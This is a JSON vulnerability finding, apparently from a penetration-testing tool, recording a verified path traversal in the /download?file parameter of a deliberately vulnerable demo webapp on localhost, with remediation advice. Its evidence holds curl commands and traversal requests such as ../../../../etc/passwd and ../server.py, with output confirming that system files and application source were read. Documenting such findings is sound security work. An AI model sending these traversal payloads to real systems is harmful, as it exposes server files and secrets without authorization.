@@ -1,0 +1,129 @@
+{
+	"id": "fnd_c4624796",
+	"title": "Path traversal / arbitrary file read in /download?file parameter",
+	"severity": "high",
+	"cvss": 7.5,
+	"cwe": "CWE-22",
+	"owasp": "A01:2021",
+	"vuln_class": "path-traversal",
+	"asset_ids": [
+		"ast_b1c48d16",
+		"ast_7323d14a"
+	],
+	"endpoint": "http://127.0.0.1:18080/download?file=",
+	"parameter": "file",
+	"status": "verified",
+	"confidence": "observed",
+	"proof_basis": "executed_live",
+	"preconditions": "",
+	"evidence": [
+		{
+			"id": "ev_d8651790",
+			"kind": "http_response",
+			"title": "Path traversal ../files/welcome.txt returns file content",
+			"command": "curl -i -s \"http://127.0.0.1:18080/download?file=../files/welcome.txt\"",
+			"content": "HTTP/1.0 200 OK\nContent-Type: application/octet-stream\nContent-Length: 48\n\nWelcome to the exocomp-demos vulnerable webapp.",
+			"artifact": "./.exocomp/evidence/fnd_c4624796/ev_d8651790-evidence.txt",
+			"sha256": "0f19c17e7626b1397f6939f58704b33b5f5e2a1d0d42830054edcab977762481",
+			"size": 122,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:08:03"
+		},
+		{
+			"id": "ev_ba15a66c",
+			"kind": "http_response",
+			"title": "Error discloses /app/files base path",
+			"command": "curl -i -s \"http://127.0.0.1:18080/download?file=nonexistent.txt\"",
+			"content": "HTTP/1.0 404 Not Found\nContent-Type: text/plain; charset=utf-8\n\nCannot read nonexistent.txt: [Errno 2] No such file or directory: '/app/files/nonexistent.txt'",
+			"artifact": "./.exocomp/evidence/fnd_c4624796/ev_ba15a66c-evidence.txt",
+			"sha256": "38d0261a2c805142877b0915262fecc7a2160d42c836b820ac68bb368dd628a2",
+			"size": 158,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:08:03"
+		},
+		{
+			"id": "ev_d463e1df",
+			"kind": "unit_test",
+			"title": "Go reproduction test for path traversal in /download?file",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestPathTraversalDownload",
+			"artifact": "./.exocomp/evidence/fnd_c4624796/ev_d463e1df-path_traversal_test.go",
+			"sha256": "6b49db1a7175339afe4efdab62f98bb03f06b9457ac9032fe69300c2eb43d0cf",
+			"size": 1899,
+			"created_at": "2026-12-14 12:14:19"
+		},
+		{
+			"id": "ev_34d26411",
+			"kind": "test_run",
+			"title": "Path traversal reproduction test run (exit 0)",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestPathTraversalDownload",
+			"exit_code": 0,
+			"environment": {
+				"TARGET": "http://127.0.0.1:18080",
+				"container": "none",
+				"network": "sandbox-host",
+				"runner": "sandbox-host go toolchain"
+			},
+			"content": "=== RUN   TestPathTraversalDownload\n    path_traversal_test.go:37: source candidate ../app.py: status=404 body-prefix=\"Cannot read ../app.py: [Errno 2] No such file or directory: '/app/files/../app.p\"\n    path_traversal_test.go:37: source candidate ../main.py: status=404 body-prefix=\"Cannot read ../main.py: [Errno 2] No such file or directory: '/app/files/../main\"\n    path_traversal_test.go:37: source candidate ../server.py: status=200 body-prefix=\"#!/usr/bin/env python3\\n\\nimport html\\nimport os\\nimport sqlite3\\nimport subprocess\\ni\"\n    path_traversal_test.go:44: Path traversal confirmed: /etc/passwd readable outside /app/files\n--- PASS: TestPathTraversalDownload (0.00s)\nPASS\nok  \treproducer/poc\t0.006s",
+			"artifact": "./.exocomp/evidence/fnd_c4624796/ev_34d26411-evidence.txt",
+			"sha256": "dd0c7ae3180ed37fcbabe61f4d5c044fb3d96006dfb47b57f81f61c3dbf96d80",
+			"size": 713,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 12:14:19"
+		},
+		{
+			"id": "ev_7f1f79c7",
+			"kind": "http_response",
+			"title": "Arbitrary file read of /etc/passwd outside /app/files",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestPathTraversalDownload (GET /download?file=../../../../etc/passwd)",
+			"artifact": "./.exocomp/evidence/fnd_c4624796/ev_7f1f79c7-traversal_etc_passwd.txt",
+			"sha256": "e6874f077a5c7863130d001b469ccdeff0f3d67596b6414011205850a1411e66",
+			"size": 1058,
+			"created_at": "2026-12-14 12:14:34"
+		},
+		{
+			"id": "ev_2358a6d1",
+			"kind": "http_response",
+			"title": "Arbitrary file read of /app/server.py application source",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestPathTraversalDownload (GET /download?file=../server.py)",
+			"artifact": "./.exocomp/evidence/fnd_c4624796/ev_2358a6d1-traversal_app_source.txt",
+			"sha256": "cacae5a790851148e2b5acd1cb896bacfdcbfebea536d7ecc265bb96b6c88026",
+			"size": 10120,
+			"created_at": "2026-12-14 12:14:34"
+		},
+		{
+			"id": "ev_37508f7f",
+			"kind": "http_response",
+			"title": "Baseline download of welcome.txt",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestPathTraversalDownload (GET /download?file=welcome.txt)",
+			"artifact": "./.exocomp/evidence/fnd_c4624796/ev_37508f7f-traversal_baseline.txt",
+			"sha256": "41792ed6869a34a6f9aa6596045366cd0f0a54105ec3e754a47e0f80f50c37a8",
+			"size": 255,
+			"created_at": "2026-12-14 12:14:34"
+		},
+		{
+			"id": "ev_0bbcfac6",
+			"kind": "http_response",
+			"title": "Path traversal ../files/welcome.txt returns file content",
+			"source": "reproducer",
+			"command": "go test -v ./poc/ -run TestPathTraversalDownload (GET /download?file=../files/welcome.txt)",
+			"artifact": "./.exocomp/evidence/fnd_c4624796/ev_0bbcfac6-traversal_dotdot.txt",
+			"sha256": "4160a7d3960b5be6068310ef7d4b4743554c1928094c441cf026bb086df40638",
+			"size": 264,
+			"created_at": "2026-12-14 12:14:34"
+		}
+	],
+	"reproduction": "1. GET /download?file=welcome.txt -\u003e 200 returns file content. 2. GET /download?file=../files/welcome.txt -\u003e 200 returns the same content, confirming ../ is honored. 3. GET /download?file=nonexistent.txt -\u003e 404 \"Cannot read nonexistent.txt: [Errno 2] No such file or directory: '/app/files/nonexistent.txt'\" (discloses base path).",
+	"impact": "The file parameter is used to construct a filesystem path under /app/files without sanitization. Directory traversal sequences are honored, allowing reading arbitrary files from the server (e.g. application source or the hidden flag referenced by the search notes).",
+	"remediation": "Resolve and canonicalize the path, verify it stays within an allow-listed directory, and do not reflect filesystem errors to users.",
+	"counterevidence": "",
+	"source_scan_id": "",
+	"created_at": "2026-12-14 12:07:49",
+	"updated_at": "2026-12-14 12:14:40",
+	"verified_at": "2026-12-14 12:14:40",
+	"verified_by": "Ansel Proofais"
+}
